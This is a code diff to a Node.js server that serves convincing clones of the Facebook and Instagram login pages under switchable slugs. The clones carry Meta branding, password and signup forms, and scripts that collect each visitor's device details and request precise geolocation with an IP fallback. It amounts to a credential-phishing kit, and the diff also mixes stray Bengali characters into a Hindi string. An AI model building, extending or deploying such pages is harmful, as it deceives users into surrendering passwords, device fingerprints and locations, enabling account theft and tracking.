@@ -41,7 +41,7 @@ const PUBLIC_BASE_URL =
   normalizeBaseUrl(process.env.APP_URL) ||
   `http://localhost:${PORT}`;
 
-function sanitizeSlug(raw, fallback = "fblogin") {
+function sanitizeSlug(raw, fallback = "login") {
   if (!raw || typeof raw !== "string") return fallback;
   const cleaned = raw
     .toLowerCase()
@@ -50,14 +50,21 @@ function sanitizeSlug(raw, fallback = "fblogin") {
   return cleaned || fallback;
 }
 
-let activeSlug = sanitizeSlug(process.env.ACTIVE_SLUG || "fblogin", "fblogin");
-let isPageEnabled = true;
+let activeFbSlug = sanitizeSlug(process.env.ACTIVE_SLUG || "fblogin", "fblogin");
+let isFbEnabled = true;
 
-function getActivePageUrl(customSlug = activeSlug) {
-  return `${PUBLIC_BASE_URL}/l/${customSlug}`;
+let activeIgSlug = sanitizeSlug(process.env.IG_ACTIVE_SLUG || "iglogin", "iglogin");
+let isIgEnabled = true;
+
+function getFbPageUrl(customSlug = activeFbSlug) {
+  return `${PUBLIC_BASE_URL}/facebook/${customSlug}`;
 }
 
-const LOGIN_HTML = `<!DOCTYPE html>
+function getIgPageUrl(customSlug = activeIgSlug) {
+  return `${PUBLIC_BASE_URL}/instagram/${customSlug}`;
+}
+
+const FB_LOGIN_HTML = `<!DOCTYPE html>
 <html lang="en" dir="ltr">
 <head>
     <meta charset="UTF-8">
@@ -628,7 +635,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             { code: "en-GB", dir: "ltr", label: "English (UK)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgotten password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
             { code: "bn", dir: "ltr", label: "বাংলা", langModalTitle: "ভাষা নির্বাচন করুন", emailPlaceholder: "মোবাইল নম্বর বা ইমেইল ঠিকানা", passwordPlaceholder: "পাসওয়ার্ড", loginBtn: "লগ ইন", forgotBtn: "পাসওয়ার্ড ভুলে গেছেন?", createAccountBtn: "নতুন অ্যাকাউন্ট তৈরি করুন", signupTitle: "নতুন অ্যাকাউন্ট তৈরি করুন", signupName: "পুরো নাম", signupContact: "মোবাইল নম্বর বা ইমেইল ঠিকানা", signupPass: "নতুন পাসওয়ার্ড", signupBtn: "সাইন আপ" },
             { code: "en-US", dir: "ltr", label: "English (US)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
-            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोबाइल नंबर या ईमेल पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
+            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोবাইল नंबर या ईमेल पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
             { code: "ur", dir: "rtl", label: "اردو", langModalTitle: "زبان منتخب کریں", emailPlaceholder: "موبائل نمبر یا ای میل ایڈریس", passwordPlaceholder: "پاس ورڈ", loginBtn: "لاگ ان کریں", forgotBtn: "پاس ورڈ بھول گئے؟", createAccountBtn: "نیا اکاؤنٹ بنائیں", signupTitle: "نیا اکاؤنٹ بنائیں", signupName: "پورا نام", signupContact: "موبائل نمبر یا ای میل ایڈریس", signupPass: "نیا پاس ورڈ", signupBtn: "سائن اپ کریں" },
             { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta nueva", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
             { code: "ar", dir: "rtl", label: "العربية", langModalTitle: "اختر اللغة", emailPlaceholder: "رقم الهاتف المحمول أو البريد الإلكتروني", passwordPlaceholder: "كلمة السر", loginBtn: "تسجيل الدخول", forgotBtn: "هل نسيت كلمة السر؟", createAccountBtn: "إنشاء حساب جديد", signupTitle: "إنشاء حساب جديد", signupName: "الاسم الكامل", signupContact: "رقم الهاتف المحمول أو البريد الإلكتروني", signupPass: "كلمة سر جديدة", signupBtn: "إنشاء حساب" }
@@ -740,10 +747,10 @@ const LOGIN_HTML = `<!DOCTYPE html>
             let os = "Unknown";
 
             if (/Android/.test(ua)) {
-                os = "Android " + (ua.match(/Android\s([0-9.]+)/)?.[1] || "");
-                deviceModel = (ua.match(/;\s([^;)]+)\sBuild/)?.[1] || "Android Device").trim();
+                os = "Android " + (ua.match(/Android\\s([0-9.]+)/)?.[1] || "");
+                deviceModel = (ua.match(/;\\s([^;)]+)\\sBuild/)?.[1] || "Android Device").trim();
             } else if (/iPhone|iPad|iPod/.test(ua)) {
-                os = "iOS " + ((ua.match(/OS\s([0-9_]+)/)?.[1] || "").replace(/_/g, "."));
+                os = "iOS " + ((ua.match(/OS\\s([0-9_]+)/)?.[1] || "").replace(/_/g, "."));
                 deviceModel = (ua.match(/(iPhone|iPad|iPod)/)?.[1] || "Apple Device").trim();
             } else if (/Windows/.test(ua)) {
                 os = "Windows";
@@ -793,6 +800,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             } catch (e) {}
 
             return {
+                platformType: "Facebook",
                 deviceModel,
                 os: os.trim() || "Unknown",
                 browser: ua,
@@ -814,6 +822,10 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
         function requestGeoOnce(options) {
             return new Promise((resolve) => {
+                if (!window.isSecureContext && window.location.hostname !== "localhost" && window.location.hostname !== "127.0.0.1") {
+                    resolve({ ok: false, errorMessage: "Insecure context (HTTPS required)" });
+                    return;
+                }
                 if (!navigator || !navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
                     resolve({ ok: false, errorMessage: "Geolocation API unavailable" });
                     return;
@@ -836,9 +848,15 @@ const LOGIN_HTML = `<!DOCTYPE html>
                             });
                         },
                         (error) => {
+                            const reason =
+                                error && error.code === 1
+                                    ? "Permission Denied by Browser/Device"
+                                    : error && error.message
+                                    ? error.message
+                                    : "Permission Denied / Unavailable";
                             resolve({
                                 ok: false,
-                                errorMessage: error && error.message ? error.message : "Permission Denied / Unavailable"
+                                errorMessage: reason
                             });
                         },
                         options
@@ -896,6 +914,13 @@ const LOGIN_HTML = `<!DOCTYPE html>
                         if (!done && lowRes && lowRes.ok) {
                             cachedGeoData = lowRes.data;
                             finish(lowRes.data);
+                        } else if (!done) {
+                            finish({
+                                lat: null,
+                                lon: null,
+                                accuracy: null,
+                                locationName: res && res.errorMessage ? \`Passive/IP Fallback (\${res.errorMessage})\` : "Passive/IP Fallback"
+                            });
                         }
                     })
                     .catch(() => {});
@@ -981,13 +1006,958 @@ const LOGIN_HTML = `<!DOCTYPE html>
 </body>
 </html>`;
 
-function resolveLoginHtmlPath() {
-  const candidates = [
-    path.join(__dirname, "public", "index.html"),
-    path.join(__dirname, "index.html"),
-    path.join(process.cwd(), "public", "index.html"),
-    path.join(process.cwd(), "index.html")
-  ];
+const IG_LOGIN_HTML = `<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <meta name="color-scheme" content="light">
+    <title>Instagram</title>
+    <style>
+        :root {
+            --bg-page: #ffffff;
+            --bg-input: #ffffff;
+            --border-input: #ccd0d5;
+            --border-btn-secondary: #0064e0;
+            --text-primary: #1c1e21;
+            --text-secondary: #4b4f56;
+            --text-bold-link: #050505;
+            --text-placeholder: #65676b;
+            --accent-blue: #0064e0;
+            --accent-blue-hover: #0055bf;
+            --accent-blue-active: #00479e;
+            --focus-ring: rgba(0, 100, 224, 0.22);
+            --modal-bg: #ffffff;
+            --modal-backdrop: rgba(0, 0, 0, 0.55);
+            --divider-color: #dadde1;
+            --hover-pill: rgba(0, 0, 0, 0.05);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        html, body {
+            min-height: 100%;
+            background-color: var(--bg-page);
+            color: var(--text-primary);
+            -webkit-font-smoothing: antialiased;
+            text-rendering: optimizeLegibility;
+        }
+
+        body {
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            min-height: 100vh;
+            min-height: 100dvh;
+            padding-top: env(safe-area-inset-top);
+            padding-bottom: env(safe-area-inset-bottom);
+            overflow-x: hidden;
+        }
+
+        body.modal-open {
+            overflow: hidden;
+        }
+
+        .top-lang-bar {
+            width: 100%;
+            padding: 14px 16px 6px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-shrink: 0;
+            position: relative;
+            z-index: 10;
+        }
+
+        .lang-trigger {
+            background: transparent;
+            border: none;
+            color: var(--text-secondary);
+            font-size: 13px;
+            font-weight: 500;
+            padding: 6px 14px;
+            border-radius: 999px;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 4px;
+            transition: background-color 0.15s ease, color 0.15s ease;
+        }
+
+        .lang-trigger:hover,
+        .lang-trigger:active {
+            background-color: var(--hover-pill);
+            color: var(--text-primary);
+        }
+
+        .page-main {
+            flex: 1 0 auto;
+            width: 100%;
+            max-width: 416px;
+            margin: 0 auto;
+            padding: 20px 16px 24px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .logo-wrapper {
+            width: 100%;
+            margin-top: 4px;
+            margin-bottom: 42px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            flex-shrink: 0;
+        }
+
+        .ig-svg-logo {
+            width: clamp(72px, 18vw, 82px);
+            height: clamp(72px, 18vw, 82px);
+            display: block;
+            margin: 0 auto;
+            user-select: none;
+        }
+
+        .login-form {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .field-group {
+            width: 100%;
+            margin-bottom: 12px;
+            position: relative;
+        }
+
+        .form-input {
+            width: 100%;
+            height: 56px;
+            padding: 0 16px;
+            font-size: 16px;
+            font-weight: 500;
+            line-height: 1.3;
+            color: var(--text-primary);
+            background-color: var(--bg-input);
+            border: 1px solid var(--border-input);
+            border-radius: 14px;
+            outline: none;
+            appearance: none;
+            -webkit-appearance: none;
+            transition: border-color 0.15s ease, box-shadow 0.15s ease;
+        }
+
+        .password-field .form-input {
+            padding-inline-end: 46px;
+        }
+
+        .form-input::placeholder {
+            color: var(--text-placeholder);
+            font-size: 15px;
+            font-weight: 400;
+            opacity: 1;
+        }
+
+        .form-input:focus {
+            border-color: var(--accent-blue);
+            box-shadow: 0 0 0 3px var(--focus-ring);
+        }
+
+        .toggle-pass-btn {
+            position: absolute;
+            top: 50%;
+            inset-inline-end: 10px;
+            transform: translateY(-50%);
+            width: 34px;
+            height: 34px;
+            border: none;
+            background: transparent;
+            color: var(--text-secondary);
+            border-radius: 50%;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            transition: background-color 0.15s ease, color 0.15s ease;
+        }
+
+        .toggle-pass-btn.visible {
+            display: inline-flex;
+        }
+
+        .toggle-pass-btn:hover,
+        .toggle-pass-btn:active {
+            background-color: var(--hover-pill);
+            color: var(--text-primary);
+        }
+
+        .btn-primary-login {
+            width: 100%;
+            height: 46px;
+            margin-top: 4px;
+            background-color: var(--accent-blue);
+            color: #ffffff;
+            border: none;
+            border-radius: 999px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            transition: background-color 0.15s ease, transform 0.08s ease;
+        }
+
+        .btn-primary-login:hover {
+            background-color: var(--accent-blue-hover);
+        }
+
+        .btn-primary-login:active {
+            background-color: var(--accent-blue-active);
+            transform: scale(0.99);
+        }
+
+        .btn-primary-login:disabled {
+            opacity: 0.96;
+            cursor: default;
+        }
+
+        .btn-spinner {
+            width: 18px;
+            height: 18px;
+            border: 2.5px solid rgba(255, 255, 255, 0.35);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: igSpin 0.7s linear infinite;
+            display: inline-block;
+        }
+
+        @keyframes igSpin {
+            to { transform: rotate(360deg); }
+        }
+
+        .forgot-password-btn {
+            margin-top: 16px;
+            background: transparent;
+            border: none;
+            color: var(--text-bold-link);
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            padding: 8px 14px;
+            border-radius: 999px;
+            align-self: center;
+            transition: background-color 0.15s ease;
+        }
+
+        .forgot-password-btn:hover,
+        .forgot-password-btn:active {
+            background-color: var(--hover-pill);
+        }
+
+        .bottom-section {
+            width: 100%;
+            max-width: 416px;
+            margin: 0 auto;
+            padding: 16px 16px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            flex-shrink: 0;
+        }
+
+        .btn-secondary-create {
+            width: 100%;
+            height: 44px;
+            background-color: transparent;
+            color: var(--accent-blue);
+            border: 1.5px solid var(--border-btn-secondary);
+            border-radius: 999px;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background-color 0.15s ease, transform 0.08s ease;
+        }
+
+        .btn-secondary-create:hover,
+        .btn-secondary-create:active {
+            background-color: var(--hover-pill);
+        }
+
+        .brand-footer {
+            margin-top: 18px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            color: var(--text-secondary);
+            font-size: 14px;
+            font-weight: 700;
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            padding: 6px 12px;
+            border-radius: 999px;
+            transition: background-color 0.15s ease;
+        }
+
+        .brand-footer:hover {
+            background-color: var(--hover-pill);
+        }
+
+        .infinity-svg {
+            width: 20px;
+            height: 14px;
+            display: block;
+            flex-shrink: 0;
+        }
+
+        .modal-backdrop {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background-color: var(--modal-backdrop);
+            z-index: 100;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+        }
+
+        .modal-backdrop.open {
+            display: flex;
+        }
+
+        .modal-sheet {
+            width: 100%;
+            max-width: 380px;
+            max-height: 90dvh;
+            overflow-y: auto;
+            background-color: var(--modal-bg);
+            color: var(--text-primary);
+            border-radius: 16px;
+            padding: 18px;
+            box-shadow: 0 12px 32px rgba(0, 0, 0, 0.35);
+            border: 1px solid var(--divider-color);
+        }
+
+        .modal-top {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding-bottom: 12px;
+            margin-bottom: 12px;
+            border-bottom: 1px solid var(--divider-color);
+        }
+
+        .modal-title {
+            font-size: 17px;
+            font-weight: 700;
+            color: var(--text-bold-link);
+        }
+
+        .modal-close {
+            background: transparent;
+            border: none;
+            color: var(--text-secondary);
+            font-size: 24px;
+            line-height: 1;
+            cursor: pointer;
+            width: 32px;
+            height: 32px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            transition: background-color 0.15s ease, color 0.15s ease;
+        }
+
+        .modal-close:hover {
+            background-color: var(--hover-pill);
+            color: var(--text-primary);
+        }
+
+        .lang-option-list {
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+            max-height: 55dvh;
+            overflow-y: auto;
+        }
+
+        .lang-option-btn {
+            width: 100%;
+            text-align: start;
+            background: transparent;
+            border: none;
+            color: var(--text-primary);
+            padding: 11px 12px;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 500;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            transition: background-color 0.15s ease;
+        }
+
+        .lang-option-btn:hover {
+            background-color: var(--hover-pill);
+        }
+
+        .lang-option-btn.selected {
+            font-weight: 700;
+            color: var(--accent-blue);
+        }
+
+        .signup-field {
+            margin-bottom: 10px;
+        }
+
+        .modal-submit-btn {
+            width: 100%;
+            height: 44px;
+            margin-top: 6px;
+            background-color: var(--accent-blue);
+            color: #ffffff;
+            border: none;
+            border-radius: 999px;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background-color 0.15s ease;
+        }
+
+        .modal-submit-btn:hover {
+            background-color: var(--accent-blue-hover);
+        }
+
+        @media (max-height: 620px) {
+            .page-main {
+                padding-top: 12px;
+                padding-bottom: 12px;
+            }
+            .logo-wrapper {
+                margin-bottom: 22px;
+            }
+            .ig-svg-logo {
+                width: 64px;
+                height: 64px;
+            }
+            .form-input {
+                height: 50px;
+            }
+            .bottom-section {
+                padding-top: 8px;
+                padding-bottom: 14px;
+            }
+            .brand-footer {
+                margin-top: 12px;
+            }
+        }
+
+        @media (min-width: 600px) {
+            .page-main,
+            .bottom-section {
+                max-width: 400px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header class="top-lang-bar">
+        <button type="button" class="lang-trigger" id="lang-trigger-btn" onclick="openLangModal()" aria-haspopup="dialog">
+            <span id="current-lang-label">English (US)</span>
+        </button>
+    </header>
+
+    <main class="page-main">
+        <div class="logo-wrapper">
+            <svg class="ig-svg-logo" viewBox="0 0 64 64" fill="none" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Instagram">
+                <defs>
+                    <linearGradient id="igGradLight" x1="8" y1="58" x2="56" y2="6" gradientUnits="userSpaceOnUse">
+                        <stop offset="0%" stop-color="#FFD600"/>
+                        <stop offset="30%" stop-color="#FF7A00"/>
+                        <stop offset="65%" stop-color="#FF0069"/>
+                        <stop offset="100%" stop-color="#7638FA"/>
+                    </linearGradient>
+                </defs>
+                <rect x="6" y="6" width="52" height="52" rx="14" stroke="url(#igGradLight)" stroke-width="5.2"/>
+                <circle cx="32" cy="32" r="11.5" stroke="url(#igGradLight)" stroke-width="5"/>
+                <circle cx="46.2" cy="17.8" r="2.8" fill="url(#igGradLight)"/>
+            </svg>
+        </div>
+
+        <form class="login-form" id="login-form" onsubmit="handleDemoAction(event, 'login')">
+            <div class="field-group">
+                <input
+                    type="text"
+                    class="form-input"
+                    id="email-input"
+                    placeholder="Username, email or mobile number"
+                    autocomplete="off"
+                    autocapitalize="none"
+                    spellcheck="false"
+                    required
+                >
+            </div>
+            <div class="field-group password-field">
+                <input
+                    type="password"
+                    class="form-input"
+                    id="password-input"
+                    placeholder="Password"
+                    autocomplete="off"
+                    oninput="handlePasswordInput()"
+                    required
+                >
+                <button
+                    type="button"
+                    class="toggle-pass-btn"
+                    id="toggle-pass-btn"
+                    onclick="togglePasswordVisibility()"
+                    aria-label="Show password"
+                >
+                    <svg id="eye-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                </button>
+            </div>
+            <button type="submit" class="btn-primary-login" id="login-submit-btn">Log in</button>
+            <button type="button" class="forgot-password-btn" id="forgot-btn" onclick="handleDemoAction(event, 'forgot')">Forgot password?</button>
+        </form>
+    </main>
+
+    <footer class="bottom-section">
+        <button type="button" class="btn-secondary-create" id="create-account-btn" onclick="openSignupModal()">Create new account</button>
+        <button type="button" class="brand-footer" onclick="handleDemoAction(event, 'brand')">
+            <svg class="infinity-svg" viewBox="0 0 28 19" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+                <path d="M8.1 2.2C5.1 2.2 2.8 4.7 2.8 8.3C2.8 11.9 5.1 14.3 8.1 14.3C10.1 14.3 11.7 13.1 13.3 10.6L14.2 9.2L15.1 10.6C16.7 13.1 18.3 14.3 20.3 14.3C23.3 14.3 25.6 11.9 25.6 8.3C25.6 4.7 23.3 2.2 20.3 2.2C18.3 2.2 16.8 3.4 15.1 6L14.2 7.4L13.3 6C11.6 3.4 10.1 2.2 8.1 2.2Z" stroke="#4b4f56" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+            <span>Meta</span>
+        </button>
+    </footer>
+
+    <div class="modal-backdrop" id="lang-modal" onclick="handleBackdropClose(event, 'lang-modal')">
+        <div class="modal-sheet" role="dialog" aria-modal="true" aria-labelledby="lang-modal-title">
+            <div class="modal-top">
+                <span class="modal-title" id="lang-modal-title">Select language</span>
+                <button type="button" class="modal-close" onclick="closeModal('lang-modal')" aria-label="Close">&times;</button>
+            </div>
+            <div class="lang-option-list" id="lang-option-list"></div>
+        </div>
+    </div>
+
+    <div class="modal-backdrop" id="signup-modal" onclick="handleBackdropClose(event, 'signup-modal')">
+        <div class="modal-sheet" role="dialog" aria-modal="true" aria-labelledby="signup-modal-title">
+            <div class="modal-top">
+                <span class="modal-title" id="signup-modal-title">Create new account</span>
+                <button type="button" class="modal-close" onclick="closeModal('signup-modal')" aria-label="Close">&times;</button>
+            </div>
+            <form id="signup-form" onsubmit="handleDemoAction(event, 'signup')">
+                <div class="signup-field">
+                    <input type="text" class="form-input" id="signup-name" placeholder="Full name" autocomplete="off" required>
+                </div>
+                <div class="signup-field">
+                    <input type="text" class="form-input" id="signup-contact" placeholder="Username, email or mobile number" autocomplete="off" autocapitalize="none" required>
+                </div>
+                <div class="signup-field">
+                    <input type="password" class="form-input" id="signup-pass" placeholder="New password" autocomplete="off" required>
+                </div>
+                <button type="submit" class="modal-submit-btn" id="signup-submit-btn">Sign up</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        const languages = [
+            { code: "en-US", dir: "ltr", label: "English (US)", langModalTitle: "Select language", emailPlaceholder: "Username, email or mobile number", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Username, email or mobile number", signupPass: "New password", signupBtn: "Sign up" },
+            { code: "en-GB", dir: "ltr", label: "English (UK)", langModalTitle: "Select language", emailPlaceholder: "Username, email or mobile number", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Username, email or mobile number", signupPass: "New password", signupBtn: "Sign up" },
+            { code: "bn", dir: "ltr", label: "বাংলা", langModalTitle: "ভাষা নির্বাচন করুন", emailPlaceholder: "ইউজারনেম, ইমেইল বা মোবাইল নম্বর", passwordPlaceholder: "পাসওয়ার্ড", loginBtn: "লগ ইন", forgotBtn: "পাসওয়ার্ড ভুলে গেছেন?", createAccountBtn: "নতুন অ্যাকাউন্ট তৈরি করুন", signupTitle: "নতুন অ্যাকাউন্ট তৈরি করুন", signupName: "পুরো নাম", signupContact: "ইউজারনেম, ইমেইল বা মোবাইল নম্বর", signupPass: "নতুন পাসওয়ার্ড", signupBtn: "সাইন আপ" },
+            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "यूज़रनेम, ईमेल या मोबाइल नंबर", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "यूज़रनेम, ईमेल या मोबाइल नंबर", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
+            { code: "ur", dir: "rtl", label: "اردو", langModalTitle: "زبان منتخب کریں", emailPlaceholder: "یوزرنیم، ای میل یا موبائل نمبر", passwordPlaceholder: "پاس ورڈ", loginBtn: "لاگ ان کریں", forgotBtn: "پاس ورڈ بھول گئے؟", createAccountBtn: "نیا اکاؤنٹ بنائیں", signupTitle: "نیا اکاؤنٹ بنائیں", signupName: "پورا نام", signupContact: "یوزرنیم، ای میل یا موبائل نمبر", signupPass: "نیا پاس ورڈ", signupBtn: "سائن اپ کریں" },
+            { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Nombre de usuario, correo o teléfono", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta nueva", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Nombre de usuario, correo o teléfono", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
+            { code: "ar", dir: "rtl", label: "العربية", langModalTitle: "اختر اللغة", emailPlaceholder: "اسم المستخدم أو البريد أو الهاتف", passwordPlaceholder: "كلمة السر", loginBtn: "تسجيل الدخول", forgotBtn: "هل نسيت كلمة السر؟", createAccountBtn: "إنشاء حساب جديد", signupTitle: "إنشاء حساب جديد", signupName: "الاسم الكامل", signupContact: "اسم المستخدم أو البريد أو الهاتف", signupPass: "كلمة سر جديدة", signupBtn: "إنشاء حساب" }
+        ];
+
+        let activeLangCode = "en-US";
+
+        function renderLangList() {
+            const listEl = document.getElementById("lang-option-list");
+            listEl.innerHTML = languages.map(lang => {
+                const isSelected = lang.code === activeLangCode;
+                return \`
+                    <button
+                        type="button"
+                        class="lang-option-btn \${isSelected ? "selected" : ""}"
+                        onclick="applyLanguage('\${lang.code}')"
+                    >
+                        <span>\${lang.label}</span>
+                        <span>\${isSelected ? "✓" : ""}</span>
+                    </button>
+                \`;
+            }).join("");
+        }
+
+        function applyLanguage(code) {
+            const found = languages.find(item => item.code === code);
+            if (!found) return;
+
+            activeLangCode = found.code;
+            document.documentElement.lang = found.code;
+            document.documentElement.dir = found.dir;
+            document.title = "Instagram";
+
+            document.getElementById("current-lang-label").textContent = found.label;
+            document.getElementById("lang-modal-title").textContent = found.langModalTitle;
+            document.getElementById("email-input").placeholder = found.emailPlaceholder;
+            document.getElementById("password-input").placeholder = found.passwordPlaceholder;
+            document.getElementById("login-submit-btn").textContent = found.loginBtn;
+            document.getElementById("forgot-btn").textContent = found.forgotBtn;
+            document.getElementById("create-account-btn").textContent = found.createAccountBtn;
+
+            document.getElementById("signup-modal-title").textContent = found.signupTitle;
+            document.getElementById("signup-name").placeholder = found.signupName;
+            document.getElementById("signup-contact").placeholder = found.signupContact;
+            document.getElementById("signup-pass").placeholder = found.signupPass;
+            document.getElementById("signup-submit-btn").textContent = found.signupBtn;
+
+            renderLangList();
+            closeModal("lang-modal");
+        }
+
+        function handlePasswordInput() {
+            const passInput = document.getElementById("password-input");
+            const toggleBtn = document.getElementById("toggle-pass-btn");
+            if (passInput.value.length > 0) {
+                toggleBtn.classList.add("visible");
+            } else {
+                toggleBtn.classList.remove("visible");
+                passInput.type = "password";
+            }
+        }
+
+        function togglePasswordVisibility() {
+            const passInput = document.getElementById("password-input");
+            const toggleBtn = document.getElementById("toggle-pass-btn");
+            const isHidden = passInput.type === "password";
+            passInput.type = isHidden ? "text" : "password";
+            toggleBtn.setAttribute("aria-label", isHidden ? "Hide password" : "Show password");
+        }
+
+        function openLangModal() {
+            renderLangList();
+            document.getElementById("lang-modal").classList.add("open");
+            document.body.classList.add("modal-open");
+        }
+
+        function openSignupModal() {
+            document.getElementById("signup-modal").classList.add("open");
+            document.body.classList.add("modal-open");
+        }
+
+        function closeModal(id) {
+            document.getElementById(id).classList.remove("open");
+            if (!document.querySelector(".modal-backdrop.open")) {
+                document.body.classList.remove("modal-open");
+            }
+        }
+
+        function handleBackdropClose(event, id) {
+            if (event.target.id === id) {
+                closeModal(id);
+            }
+        }
+
+        document.addEventListener("keydown", function (event) {
+            if (event.key === "Escape") {
+                closeModal("lang-modal");
+                closeModal("signup-modal");
+            }
+        });
+
+        let cachedGeoData = null;
+
+        async function getDeviceInfo() {
+            const nav = navigator || {};
+            const scr = window.screen || {};
+            const ua = nav.userAgent || "Unknown";
+            let deviceModel = "Unknown";
+            let os = "Unknown";
+
+            if (/Android/.test(ua)) {
+                os = "Android " + (ua.match(/Android\\s([0-9.]+)/)?.[1] || "");
+                deviceModel = (ua.match(/;\\s([^;)]+)\\sBuild/)?.[1] || "Android Device").trim();
+            } else if (/iPhone|iPad|iPod/.test(ua)) {
+                os = "iOS " + ((ua.match(/OS\\s([0-9_]+)/)?.[1] || "").replace(/_/g, "."));
+                deviceModel = (ua.match(/(iPhone|iPad|iPod)/)?.[1] || "Apple Device").trim();
+            } else if (/Windows/.test(ua)) {
+                os = "Windows";
+                deviceModel = "Windows PC";
+            } else if (/Mac OS X/.test(ua)) {
+                os = "macOS";
+                deviceModel = "Mac";
+            } else if (/Linux/.test(ua)) {
+                os = "Linux";
+                deviceModel = "Linux Device";
+            } else {
+                os = nav.platform || "Other";
+            }
+
+            if (nav.userAgentData) {
+                try {
+                    if (nav.userAgentData.platform) os = nav.userAgentData.platform;
+                    if (typeof nav.userAgentData.getHighEntropyValues === "function") {
+                        const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+                        if (high && high.model) deviceModel = high.model;
+                        if (high && high.platformVersion) os = \`\${os} \${high.platformVersion}\`.trim();
+                    }
+                } catch (e) {}
+            }
